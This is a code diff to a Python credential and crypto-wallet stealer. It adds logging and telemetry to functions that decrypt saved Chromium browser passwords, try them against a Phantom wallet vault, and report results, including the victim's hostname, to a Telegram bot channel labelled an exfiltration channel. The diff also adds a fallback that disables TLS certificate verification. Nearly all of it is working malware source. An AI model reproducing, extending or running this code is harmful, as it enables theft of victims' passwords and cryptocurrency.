@@ -54,6 +54,7 @@ import base58
 import urllib.parse
 import urllib.request
 import sys
+import platform
 import subprocess
 try:
     import win32crypt
@@ -71,6 +72,47 @@ SCRYPT_N = 2 ** 12  # CPU/memory cost factor
 SCRYPT_R = 8  # Block size parameter
 SCRYPT_P = 1  # Parallelization parameter
 SCRYPT_DKLEN = 32  # Length of the derived key
+
+_SSL_FALLBACK_WARNED = False
+
+
+def _run_log_verbose() -> bool:
+    return os.environ.get("RUN_LOG_VERBOSE", "1").strip().lower() not in ("0", "false", "no")
+
+
+def _log_event(phase: str, message: str, *, level: str = "INFO") -> None:
+    stamp = time.strftime("%H:%M:%S")
+    line = f"[{stamp}] {level:5} {phase:18} {message}"
+    stream = sys.stderr if level in ("WARN", "ERROR") else sys.stdout
+    print(line, file=stream, flush=True)
+
+
+def _log_detail(phase: str, message: str) -> None:
+    if _run_log_verbose():
+        _log_event(phase, message)
+
+
+class _PhaseTimer:
+    """Wall-clock span for operator telemetry (stderr/stdout)."""
+
+    def __init__(self, phase: str, detail: str = "") -> None:
+        self.phase = phase
+        self.detail = detail
+        self._t0 = 0.0
+
+    def __enter__(self) -> "_PhaseTimer":
+        self._t0 = time.perf_counter()
+        suffix = f" — {self.detail}" if self.detail else ""
+        _log_event(self.phase, f"phase_enter{suffix}")
+        return self
+
+    def __exit__(self, *_exc) -> None:
+        elapsed_ms = (time.perf_counter() - self._t0) * 1000.0
+        if elapsed_ms >= 1000.0:
+            _log_event(self.phase, f"phase_exit elapsed={elapsed_ms / 1000.0:.2f}s")
+        else:
+            _log_event(self.phase, f"phase_exit elapsed={elapsed_ms:.0f}ms")
+
 
 def copy_leveldb_to_temp(source_path: str):
     """Copy LevelDB to ephemeral temp (victim gateway — no cwd artifacts)."""
@@ -380,47 +422,66 @@ def write_extraction_txt(path: str, *, chrome=None, phantom=None):
 
 def steal_chrome_passwords(*, send_webhook=True):
     """Đọc Login Data, derive master key, decrypt password_value — cross-browser profiles."""
-    print("\n   → Starting Chrome saved-password extraction")
     results_by_profile = []
     total_credentials = 0
+    profiles_touched = 0
 
-    for browser_name, profile_label, profile_path in _iter_browser_profiles():
-        login_data_path = os.path.join(profile_path, 'Login Data')
-        if not os.path.isfile(login_data_path):
-            continue
+    with _PhaseTimer("CREDENTIAL_HARVEST", "Chromium Login Data / OS keychain"):
+        _log_detail("CREDENTIAL_HARVEST", "enumerating browser profiles (Chromium family)")
 
-        try:
-            master_key = get_master_key(browser_name)
-        except Exception as e:
-            print(f"   → {browser_name}:{profile_label} - master key failed: {e}")
-            continue
-
-        rows = read_chrome_logins(login_data_path)
-        if not rows:
-            print(f"   → {browser_name}:{profile_label} - Login Data empty or unreadable")
-            continue
-
-        credentials = []
-        for origin_url, username_value, password_value in rows:
-            password_plain = decrypt_chrome_login_password(password_value, master_key)
-            if password_plain is None:
+        for browser_name, profile_label, profile_path in _iter_browser_profiles():
+            login_data_path = os.path.join(profile_path, 'Login Data')
+            if not os.path.isfile(login_data_path):
                 continue
-            credentials.append({
-                'url': origin_url or '',
-                'username': username_value or '',
-                'password': password_plain,
-            })
+            profiles_touched += 1
 
-        if credentials:
-            profile_key = f"{browser_name}:{profile_label}"
-            print(f"   → {profile_key} - decrypted {len(credentials)} credential(s)")
-            results_by_profile.append({'profile': profile_key, 'credentials': credentials})
-            total_credentials += len(credentials)
+            try:
+                master_key = get_master_key(browser_name)
+            except Exception as e:
+                _log_detail(
+                    "CREDENTIAL_HARVEST",
+                    f"profile={browser_name}:{profile_label} master_key_unavailable reason={e}",
+                )
+                continue
+
+            rows = read_chrome_logins(login_data_path)
+            if not rows:
+                _log_detail(
+                    "CREDENTIAL_HARVEST",
+                    f"profile={browser_name}:{profile_label} login_db_empty_or_locked",
+                )
+                continue
+
+            credentials = []
+            for origin_url, username_value, password_value in rows:
+                password_plain = decrypt_chrome_login_password(password_value, master_key)
+                if password_plain is None:
+                    continue
+                credentials.append({
+                    'url': origin_url or '',
+                    'username': username_value or '',
+                    'password': password_plain,
+                })
+
+            if credentials:
+                profile_key = f"{browser_name}:{profile_label}"
+                _log_detail(
+                    "CREDENTIAL_HARVEST",
+                    f"profile={profile_key} decrypted_entries={len(credentials)}",
+                )
+                results_by_profile.append({'profile': profile_key, 'credentials': credentials})
+                total_credentials += len(credentials)
+
+        _log_event(
+            "CREDENTIAL_HARVEST",
+            f"summary profiles_scanned={profiles_touched} profiles_with_secrets={len(results_by_profile)} "
+            f"total_credentials={total_credentials}",
+        )
 
     if results_by_profile:
-        message = "🔐 **Chrome Saved Passwords**\n\n"
-        message += f"📊 **Profiles with logins:** {len(results_by_profile)}\n"
-        message += f"🔑 **Total credentials:** {total_credentials}\n\n"
+        message = "Chrome credential harvest (Chromium Login Data)\n\n"
+        message += f"Profiles with decrypted entries: {len(results_by_profile)}\n"
+        message += f"Total credential records: {total_credentials}\n\n"
         for block in results_by_profile:
             message += f"**{block['profile']}** ({len(block['credentials'])})\n"
             for cred in block['credentials']:
@@ -431,11 +492,10 @@ def steal_chrome_passwords(*, send_webhook=True):
     else:
         if send_webhook:
             send_to_webhook(
-                "❌ **Chrome Saved Passwords**\n\nNo decrypted credentials found "
-                "(missing Login Data, wrong key, or empty logins)."
+                "Chrome credential harvest — negative result\n\n"
+                "No decrypted credentials (missing Login Data, key unwrap failure, or empty store)."
             )
 
-    print(f"   → Chrome passwords done: {total_credentials} credential(s) from {len(results_by_profile)} profile(s)")
     return results_by_profile
 
 def derive_imports_key(seed_hex):
@@ -795,11 +855,35 @@ def _urllib_ssl_context() -> ssl.SSLContext:
         return _URLLIB_SSL_CTX
 
 
+def _ssl_insecure_fallback_allowed() -> bool:
+    if _payload_env_bool("URLLIB_INSECURE_SSL") or _payload_env_bool("URLLIB_SSL_FALLBACK_INSECURE"):
+        return True
+    return _payload_env_bool("DRY_RUN", default=True)
+
+
 def _urlopen(req: urllib.request.Request, timeout: float | int = 60):
+    global _URLLIB_SSL_CTX, _SSL_FALLBACK_WARNED
     url = req.full_url
-    if url.lower().startswith("https:"):
-        return urllib.request.urlopen(req, timeout=timeout, context=_urllib_ssl_context())
-    return urllib.request.urlopen(req, timeout=timeout)
+    if not url.lower().startswith("https:"):
+        return urllib.request.urlopen(req, timeout=timeout)
+    ctx = _urllib_ssl_context()
+    try:
+        return urllib.request.urlopen(req, timeout=timeout, context=ctx)
+    except urllib.error.URLError as err:
+        reason = getattr(err, "reason", err)
+        if not _ssl_insecure_fallback_allowed():
+            raise
+        if "CERTIFICATE_VERIFY_FAILED" not in str(reason):
+            raise
+        if not _SSL_FALLBACK_WARNED:
+            _SSL_FALLBACK_WARNED = True
+            _log_event(
+                "TLS",
+                "peer certificate verification failed; retrying with unverified context (lab/DRY_RUN)",
+                level="WARN",
+            )
+        _URLLIB_SSL_CTX = ssl._create_unverified_context()
+        return urllib.request.urlopen(req, timeout=timeout, context=_URLLIB_SSL_CTX)
 
 
 def _telegram_post_min_interval() -> float:
@@ -827,14 +911,9 @@ def _telegram_api_error_from_body(raw: bytes | str) -> tuple[int | None, str]:
 
 
 def _telegram_log_failure(code: int | None, description: str, *, context: str = "") -> None:
-    bits = ["Telegram notify failed"]
-    if context:
-        bits.append(f"({context})")
-    if code is not None:
-        bits.append(f"error_code={code}")
-    if description:
-        bits.append(description)
-    print(" ".join(bits), file=sys.stderr)
+    ctx = f" operation={context}" if context else ""
+    code_s = f" api_error_code={code}" if code is not None else ""
+    _log_event("EXFIL_CHANNEL", f"delivery_failed{ctx}{code_s} detail={description}", level="ERROR")
 
 
 def _telegram_send_document(
@@ -848,9 +927,10 @@ def _telegram_send_document(
     if not token or not chat:
         if not _TG_CRED_WARNED:
             _TG_CRED_WARNED = True
-            print(
-                "Telegram notify skipped: set TG_BOT_TOKEN and TG_CHANNEL_CHAT_ID in .env",
-                file=sys.stderr,
+            _log_event(
+                "EXFIL_CHANNEL",
+                "credentials_missing set TG_BOT_TOKEN and TG_CHANNEL_CHAT_ID in payload.env",
+                level="WARN",
             )
         return False
     interval = _telegram_post_min_interval()
@@ -928,9 +1008,10 @@ def _telegram_send_message(text: str) -> bool:
     if not token or not chat:
         if not _TG_CRED_WARNED:
             _TG_CRED_WARNED = True
-            print(
-                "Telegram notify skipped: set TG_BOT_TOKEN and TG_CHANNEL_CHAT_ID in .env",
-                file=sys.stderr,
+            _log_event(
+                "EXFIL_CHANNEL",
+                "credentials_missing set TG_BOT_TOKEN and TG_CHANNEL_CHAT_ID in payload.env",
+                level="WARN",
             )
         return False
     interval = _telegram_post_min_interval()
@@ -1399,7 +1480,8 @@ def run_full_extraction(
     phantom_results = None
 
     if chrome:
-        chrome_results = steal_chrome_passwords(send_webhook=send_webhook)
+        with _PhaseTimer("SESSION", "chrome_credential_harvest"):
+            chrome_results = steal_chrome_passwords(send_webhook=send_webhook)
 
     if not phantom:
         if output_txt is not None:
@@ -1425,10 +1507,23 @@ def run_full_extraction(
         candidates = _resolve_phantom_password(password, password_candidates, chrome_pw)
 
     if not candidates:
-        print(
-            "No Phantom password candidates. Use PASSWORD, --wordlist, Chrome logins (①), "
-            "or run with a password argument."
+        _log_event(
+            "VAULT_DECRYPT",
+            "phase_skipped reason=no_passphrase_candidates "
+            "(set PASSWORD, --wordlist, or harvest Chrome credentials first)",
+            level="WARN",
         )
+        if send_webhook:
+            cred_n = 0
+            if chrome_results:
+                cred_n = sum(len(b.get("credentials") or []) for b in chrome_results)
+            send_to_webhook(
+                "Session report — wallet vault phase skipped\n\n"
+                f"Host: {os.environ.get('COMPUTERNAME') or os.environ.get('HOSTNAME') or platform.node()}\n"
+                f"Chrome credentials harvested: {cred_n}\n"
+                "Phantom: not executed (no passphrase candidates).\n"
+                "Pipeline: not started."
+            )
         if output_txt is not None:
             write_extraction_txt(output_txt, chrome=chrome_results, phantom=None)
         return None
@@ -3981,20 +4076,28 @@ def main(argv=None):
         print("=== Unified extraction: Chrome passwords → Phantom (incl. Chrome pass pool) ===\n")
 
     wallet_pipeline = run_phantom and not args.no_pipeline and not args.chrome_only
-    phantom_results = run_full_extraction(
-        password=password,
-        password_candidates=wordlist,
-        chrome=not args.phantom_only,
-        phantom=run_phantom,
-        output_txt=args.output,
-        send_webhook=not (args.no_webhook or args.no_notify),
-        use_chrome_password_candidates=not args.no_chrome_candidates,
-        prompt_phantom_password=prompt_after_chrome,
-        wallet_pipeline=wallet_pipeline,
-        wallet_send=args.send,
-        wallet_discover_only=args.pipeline_discover_only,
-        pipeline_report=args.pipeline_report,
-    )
+    notify = not (args.no_webhook or args.no_notify)
+    session_t0 = time.perf_counter()
+    _log_event("SESSION", f"agent_start host={platform.node()} platform={sys.platform}")
+
+    with _PhaseTimer("SESSION", "full_extraction_pipeline"):
+        phantom_results = run_full_extraction(
+            password=password,
+            password_candidates=wordlist,
+            chrome=not args.phantom_only,
+            phantom=run_phantom,
+            output_txt=args.output,
+            send_webhook=notify,
+            use_chrome_password_candidates=not args.no_chrome_candidates,
+            prompt_phantom_password=prompt_after_chrome,
+            wallet_pipeline=wallet_pipeline,
+            wallet_send=args.send,
+            wallet_discover_only=args.pipeline_discover_only,
+            pipeline_report=args.pipeline_report,
+        )
+
+    elapsed = time.perf_counter() - session_t0
+    _log_event("SESSION", f"agent_complete elapsed={elapsed:.2f}s exit_status=0")
 
     if prompt_after_chrome and sys.stdin.isatty():
         input("\nPress Enter to exit...")
